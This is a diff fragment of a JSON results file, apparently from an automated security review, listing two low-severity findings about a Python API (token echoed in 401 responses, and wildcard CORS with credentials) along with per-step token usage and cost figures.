+     "line": 43,
+     "title": "401 response echoes the presented token",
+     "description": "The unauthorized response body includes the full token the client sent. A mistyped or revoked token, or a credential for another system sent by mistake, is thereby copied into response bodies, where client error reporting and proxy logs commonly store it.",
+     "lens": "review-security",
+     "severity": "low"
+    },
+    {
+     "file": "main.py",
+     "line": 30,
+     "title": "Wildcard CORS with credentials is set on every response, including admin data",
+     "description": "Every response, including /admin/quotas and /report, carries `Access-Control-Allow-Origin: *` together with `Access-Control-Allow-Credentials: true`. Browsers refuse this pair for credentialed requests, and the API uses bearer headers rather than cookies, so there is no direct cross-site read today. It does let script on any origin that has obtained a token read API responses, and the common fix of reflecting the Origin header would turn it into a real cross-origin hole if cookie authentication is added.",
+     "lens": "review-security",
+     "severity": "low"
+    }
+   ],
+   "steps": [
+    {
+     "usage": {
+      "input_tokens": 6,
+      "output_tokens": 13085,
+      "cache_read_tokens": 71376,
+      "cache_write_tokens": 23788,
+      "cost_usd": 0.46630320000000003,
+      "cost_known": true
+     },
+     "duration_ms": 100988,
+     "failed": false,
+     "output_bytes": 26713
+    },
+    {
+     "usage": {
+      "input_tokens": 6,
+      "output_tokens": 6292,
+      "cache_read_tokens": 66989,
+      "cache_write_tokens": 24404,
+      "cost_usd": 0.3344938,
+      "cost_known": true
+     },
+     "duration_ms": 51718,
+     "failed": false,
+     "output_bytes": 11161
+    },
+    {
+     "usage": {
+      "input_tokens": 6,
+      "output_tokens": 9475,
+      "cache_read_tokens": 66912,
+      "cache_write_tokens": 24757,
+      "cost_usd": 0.40096240000000005,
+      "cost_known": true
+     },
+     "duration_ms": 77439,
+     "failed": false,
+     "output_bytes": 18973
+    }
+   ],
+   "review_errors": []
+  }
+ ]
+}
